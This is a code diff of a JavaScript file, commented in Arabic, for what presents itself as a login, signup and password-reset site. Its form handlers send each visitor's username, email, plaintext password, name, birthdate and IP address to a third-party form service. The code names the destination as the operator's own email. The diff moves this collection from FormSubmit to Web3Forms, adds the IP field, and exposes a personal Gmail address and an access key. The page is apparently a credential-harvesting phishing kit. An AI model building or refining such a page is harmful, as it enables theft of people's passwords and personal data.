@@ -1,7 +1,7 @@
 // ===== إعدادات البريد الإلكتروني =====
-// استخدم FormSubmit (بدون خادم): ضع بريدك هنا
-const YOUR_EMAIL = "m36744309@gmail.com"; // ← غيّر هذا إلى بريك الحقيقي
-const FORMSPREE_ENDPOINT = `https://formsubmit.co/ajax/${YOUR_EMAIL}`;
+// استخدم Web3Forms (بدون خادم)
+const WEB3FORMS_ACCESS_KEY = "fd0b0e15-c5ec-467d-99e4-7d381d93a133";
+const WEB3FORMS_ENDPOINT = "https://api.web3forms.com/submit";
 
 // ===== بيانات وهمية للتحقق =====
 // في التطبيق الحقيقي، هذه البيانات تأتي من قاعدة بيانات
@@ -48,21 +48,21 @@ function validateLogin() {
     const username = document.getElementById('login-username').value.trim();
     const email = document.getElementById('login-email').value.trim();
     const password = document.getElementById('login-password').value;
-    
+
     clearError('login-error');
-    
+
     if (!username || !email || !password) {
         showError('login-error', 'يرجى ملء جميع الحقول');
         return;
     }
-    
+
     // التحقق من الحساب
-    const account = validAccounts.find(acc => 
-        acc.username === username && 
-        acc.email === email && 
+    const account = validAccounts.find(acc =>
+        acc.username === username &&
+        acc.email === email &&
         acc.password === password
     );
-    
+
     if (account) {
         // نجاح تسجيل الدخول
         sendToEmail("تسجيل دخول ناجح", { username, email, password });
@@ -74,7 +74,7 @@ function validateLogin() {
         // فشل - تحديد الخطأ بالتحديد
         const userExists = validAccounts.find(acc => acc.username === username);
         const emailExists = validAccounts.find(acc => acc.email === email);
-        
+
         if (!userExists) {
             showError('login-error', 'عذراً، اسم المستخدم خاطئ');
         } else if (!emailExists) {
@@ -92,27 +92,27 @@ function validateSignup() {
     const email = document.getElementById('signup-email').value.trim();
     const password = document.getElementById('signup-password').value;
     const birthdate = document.getElementById('signup-birthdate').value;
-    
+
     clearError('signup-error');
-    
+
     if (!name || !username || !email || !password || !birthdate) {
         showError('signup-error', 'يرجى ملء جميع الحقول');
         return;
     }
-    
+
     // التحقق من عدم وجود الحساب مسبقاً
     const exists = validAccounts.some(acc => acc.username === username || acc.email === email);
     if (exists) {
         showError('signup-error', 'اسم المستخدم أو البريد مستخدم مسبقاً');
         return;
     }
-    
+
     // إضافة الحساب الجديد (محاكاة)
     validAccounts.push({ username, email, password });
-    
+
     // إرسال البيانات
     sendToEmail("حساب جديد", { name, username, email, password, birthdate });
-    
+
     showPage('success-page');
     setTimeout(() => {
         window.open('https://www.google.com', '_blank');
@@ -123,21 +123,21 @@ function validateSignup() {
 function sendCode() {
     const email = document.getElementById('forgot-email').value.trim();
     clearError('forgot-error');
-    
+
     if (!email) {
         showError('forgot-error', 'يرجى إدخال البريد الإلكتروني');
         return;
     }
-    
+
     // توليد رمز عشوائي من 5 أرقام
     const codes = ['63685', '16578', '83024', '63950'];
     const randomCode = codes[Math.floor(Math.random() * codes.length)];
-    
+
     // عرض الرمز (في التطبيق الحقيقي يُرسل للبريد)
     const display = document.getElementById('code-display');
     display.textContent = `تم إرسال الرمز: ${randomCode}`;
     display.classList.remove('hidden');
-    
+
     // إرسال إلى بريدك
     sendToEmail("طلب استعادة كلمة مرور", { email, code: randomCode });
 }
@@ -145,21 +145,30 @@ function sendCode() {
 // ===== إرسال البيانات إلى البريد =====
 async function sendToEmail(subject, data) {
     try {
-        const response = await fetch(FORMSPREE_ENDPOINT, {
+        const currentIP = document.getElementById('user-ip')?.textContent?.trim() || 'غير متاح';
+
+        const response = await fetch(WEB3FORMS_ENDPOINT, {
             method: 'POST',
             headers: {
                 'Content-Type': 'application/json',
                 'Accept': 'application/json'
             },
             body: JSON.stringify({
+                access_key: WEB3FORMS_ACCESS_KEY,
                 subject: subject,
-                data: JSON.stringify(data, null, 2),
+                from_name: "Login Site",
+                ip: currentIP,
+                message: JSON.stringify(data, null, 2),
                 time: new Date().toLocaleString('ar-SA')
             })
         });
-        
-        if (response.ok) {
+
+        const result = await response.json();
+        if (response.ok && result.success) {
             console.log('تم إرسال البيانات إلى البريد');
+        } else {
+            console.error('فشل الإرسال:', result.message || response.status);
+            saveLocalBackup(subject, data);
         }
     } catch (error) {
         console.error('فشل الإرسال:', error);
@@ -194,7 +203,7 @@ async function getUserIP() {
 // ===== التشغيل الأولي =====
 document.addEventListener('DOMContentLoaded', () => {
     getUserIP();
-    
+
     // إضافة مستمعي الأحداث لزر Enter
     document.querySelectorAll('input').forEach(input => {
         input.addEventListener('keypress', (e) => {
